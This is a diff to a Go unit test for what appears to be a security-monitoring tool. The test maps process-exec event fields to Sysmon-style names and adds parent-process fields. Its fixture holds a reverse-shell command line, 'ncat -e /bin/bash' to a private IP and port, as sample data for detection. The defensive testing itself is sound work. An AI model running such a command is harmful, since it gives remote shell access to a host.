@@ -38,7 +38,11 @@ func TestFieldsTaxonomy(t *testing.T) {
 		Binary:  "/usr/bin/ncat",
 		User:    "kroven",
 		Message: "ncat -e /bin/bash 10.0.0.5 4444",
-		Fields:  map[string]string{"dst_ip": "10.0.0.5"},
+		Fields: map[string]string{
+			"dst_ip":         "10.0.0.5",
+			"parent_binary":  "/usr/bin/zsh",
+			"parent_cmdline": "-zsh",
+		},
 	}
 	f := Fields(ev)
 	if f["Image"] != "/usr/bin/ncat" {
@@ -52,6 +56,9 @@ func TestFieldsTaxonomy(t *testing.T) {
 	}
 	if f["DestinationIp"] != "10.0.0.5" {
 		t.Errorf("dst_ip → DestinationIp eşlenmedi: %+v", f)
+	}
+	if f["ParentImage"] != "/usr/bin/zsh" || f["ParentCommandLine"] != "-zsh" {
+		t.Errorf("ebeveyn alanları eşlenmedi: %+v", f)
 	}
 	if f["embra.type"] != event.TypeProcessExec {
 		t.Errorf("ham tip korunmadı: %+v", f)
